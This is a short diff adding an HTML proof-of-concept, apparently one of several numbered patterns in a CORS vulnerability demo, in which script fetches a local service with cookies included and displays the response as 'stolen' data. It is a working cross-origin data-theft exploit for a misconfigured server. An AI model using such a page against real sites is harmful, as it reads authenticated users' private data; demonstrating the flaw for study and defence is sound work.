@@ -1,0 +1,5 @@
+<!-- Pattern 4: reflective CORS lets attacker JS READ responses, not just send -->
+<script>
+fetch("http://localhost:5000/", {credentials: "include"})
+  .then(r => r.json()).then(d => document.body.innerText = "stolen: " + JSON.stringify(d));
+</script>
